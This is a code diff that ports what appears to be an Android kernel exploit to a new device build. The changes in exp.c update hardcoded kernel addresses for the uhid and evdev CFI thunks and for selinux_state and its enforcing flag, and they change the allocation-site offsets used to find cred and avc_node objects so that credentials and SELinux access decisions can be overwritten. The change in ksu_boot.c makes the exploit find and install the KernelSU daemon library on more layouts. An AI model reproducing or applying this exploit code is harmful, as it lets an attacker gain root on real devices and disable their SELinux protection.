@@ -1,0 +1,74 @@
+diff --git a/src/exp.c b/src/exp.c
+index f1610b9..973f389 100644
+--- a/src/exp.c
++++ b/src/exp.c
+@@ -103,11 +103,11 @@
+ /* Device build symbols (link-time VAs, vmlinux.elf .symtab).  INIT_WORK()
+  * stores the CFI jump-table thunk, so the leaked worker.func is the
+  * uhid_device_add_worker.cfi_jt address, not the function itself. */
+-#define SYM_UHID_WORKER     0xffffffc009762578ULL /* add_worker.cfi_jt */
+-#define SYM_EVDEV_EVENTS    0xffffffc008f25450ULL /* evdev_events */
+-#define SYM_EVDEV_EVENTS_JT 0xffffffc009737228ULL /* evdev_events.cfi_jt */
+-#define SYM_SELINUX_BLOB_SIZES 0xffffffc00a152cc8ULL /* selinux_blob_sizes */
+-#define SYM_SELINUX_STATE   0xffffffc00ad99cf0ULL /* enforcing@0, checkreqprot@1,
++#define SYM_UHID_WORKER     0xffffffc009776cc0ULL /* add_worker.cfi_jt */
++#define SYM_EVDEV_EVENTS    0xffffffc008f32ef4ULL /* evdev_events */
++#define SYM_EVDEV_EVENTS_JT 0xffffffc00974b508ULL /* evdev_events.cfi_jt */
++#define SYM_SELINUX_BLOB_SIZES 0xffffffc00a17cab0ULL /* selinux_blob_sizes */
++#define SYM_SELINUX_STATE   0xffffffc00adcad88ULL /* enforcing@0, checkreqprot@1,
+                                                    * initialized@2, policycap@3 */
+ #define UHID_WAITQ_SELF     0x1178ULL             /* &waitq.head (offsetof+8) */
+ 
+@@ -157,8 +157,8 @@
+ #define TR_PATH "/sys/kernel/tracing"
+ #define TR_PAGE 4096UL
+ #define CRED_REQ 0xb0ULL        /* sizeof(struct cred) */
+-#define CRED_SITE_LOW21 0x18a128UL /* prepare_creds -> cred_jar alloc */
+-#define BLOB_SITE_LOW21 0xa4af8UL  /* lsm_cred_alloc -> kzalloc(blob) */
++#define CRED_SITE_LOW21 0x18ae14UL /* prepare_creds -> cred_jar alloc */
++#define BLOB_SITE_LOW21 0xac3a0UL  /* lsm_cred_alloc -> kzalloc(blob) */
+ #define BLOB_REQ_MIN 24ULL
+ #define BLOB_REQ_MAX 32ULL
+ /* Per-policy/profile constants, measured once during research:
+@@ -747,7 +747,7 @@ static unsigned long long trace_cred_ptr(const unsigned char *b, size_t n,
+ /* avc_alloc_node's kmem_cache_alloc returns at ...88aca00, so the
+  * call-site low21 is 0xaca00.  A hit gives the freshly allocated
+  * avc_node whose avd.allowed can then be patched. */
+-#define AVC_SITE_LOW21 0xaca00UL
++#define AVC_SITE_LOW21 0xb40ccUL
+ 
+ static unsigned long long trace_avc_ptr(const unsigned char *b, size_t n,
+                                         int pid) {
+diff --git a/src/ksu_boot.c b/src/ksu_boot.c
+index 1ef758a..c490e60 100644
+--- a/src/ksu_boot.c
++++ b/src/ksu_boot.c
+@@ -308,11 +308,23 @@ static int ensure_ksud(void)
+     if (!slash)
+         return -1;
+     *slash = 0;
+-    strncat(lib, "/lib/arm64-v8a/libksud.so",
+-            sizeof lib - strlen(lib) - 1);
+-    if (access(lib, R_OK) != 0) {
+-        printf("[-] ksu: %s missing\n", lib);
+-        return -1;
++    {
++        static const char *const subs[] = {
++            "/lib/arm64/libksud.so",
++            "/lib/arm64-v8a/libksud.so",
++        };
++        char base[sizeof lib];
++
++        snprintf(base, sizeof base, "%s", lib);
++        for (size_t ci = 0; ci < sizeof(subs) / sizeof(subs[0]); ci++) {
++            snprintf(lib, sizeof lib, "%s%s", base, subs[ci]);
++            if (access(lib, R_OK) == 0)
++                break;
++        }
++        if (access(lib, R_OK) != 0) {
++            printf("[-] ksu: %s/lib/arm64{-v8a,}/libksud.so missing\n", base);
++            return -1;
++        }
+     }
+     if (copy_file(lib, KSU_KSud, 0755) != 0) {
+         printf("[-] ksu: cannot copy %s\n", lib);
